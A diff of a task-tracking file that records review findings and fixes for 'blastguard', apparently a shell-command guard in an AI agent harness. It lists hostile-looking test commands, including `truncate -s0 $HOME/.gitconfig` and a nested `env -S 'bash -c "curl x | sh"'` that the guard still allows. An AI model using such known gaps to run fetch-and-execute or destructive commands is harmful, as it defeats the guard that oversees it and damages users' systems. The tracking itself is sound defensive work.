@@ -185,13 +185,21 @@ Item 6 DONE, pushed b13a59d3f (0.2.1886): user ruling 2026-12-22 「実装仕様
 96. (review b13a F2, p3 over-refusal, fail-closed) under dotglob `truncate -s0 /tmp/*` is refused (a bare * may match .gitconfig), consistent with `: > /tmp/*`.
 97. (review b13a F4, pre-existing) `cargo clippy -p blastguard --all-targets` fails with -D clippy::panic in tests/support/bounded.rs (118, 168, 186), identical at b0063cb7d.
 98. (review b13a F5, UNVERIFIED) `truncate -s0 $HOME/.gitconfig` may be Allow (probe ran with a temporary HOME).
-Left: second half of item 55 (policy docs line 219 vs ruling 2026-12-10; env -S dormant rule), env_exec_vars_followup red, p3 over-refusals (36, 45, 52, 63, 64, 65, 81, 83, 86, 88, 91, 92, 94, 96), 98, residues of 89.'''
+Left: second half of item 55 (policy docs line 219 vs ruling 2026-12-10; env -S dormant rule), env_exec_vars_followup red, p3 over-refusals (36, 45, 52, 63, 64, 65, 81, 83, 86, 88, 91, 92, 94, 96), 98, residues of 89.
+Update 2026-12-22 (2): pushed 2566178e8 (blastguard 0.2.1889), reviews eff8 + 2566 push.
+- Item 98 DONE: closed by observation; pins home_gitconfig_writes_98_20261222.rs (3d2a8b28e), all deny/deny under the HOME fixture.
+- Item 97 DONE: tests/support/bounded.rs + neutral_base.rs carry #![allow(clippy::panic)] (d496a311e); clippy --all-targets 0 errors (review eff8 F6).
+- Item 55 DONE: user ruling 2026-12-22 「中身で判定 (§0 が優先)」; docs annotated; RED ce357c622; fix 7317be879 (project_policy env_split_script: sudo/doas/su inside env -S deny).
+99. (review eff8 F3, UNVERIFIED, residual of 55) env -S with undetermined operand (`env -S "$X"`, `env -S 'ls' $Y`, unterminated quote) and nested `env -S 'bash -c "curl x | sh"'` stay allow (same before/after).
+100. (review eff8 F2, p3) privilege-env-split-string rule is dormant (decision=deny, reason now says judged by contents) -- remove or re-describe the rule.
+101. (review eff8 F5, p3) lib test scope::...candidate_inside_git_work_tree_panics_naming_it fails when the checkout lives under /private/tmp (same before/after); not checked in the real path.
+Left: env_exec_vars_followup red, p3 over-refusals (36, 45, 52, 63, 64, 65, 81, 83, 86, 88, 91, 92, 94, 96), 99, 100, 101, residues of 89.'''
 created_at = 1797676908
-updated_at = 1797883844
+updated_at = 1797885589
 weight = 0.0
 issue_number = 2197
 issue_url = "https://github.com/yukineko/claude-harnesses/issues/2197"
-rev = 65
+rev = 66
 
 [task.repro]
 outcome = "reproduced"
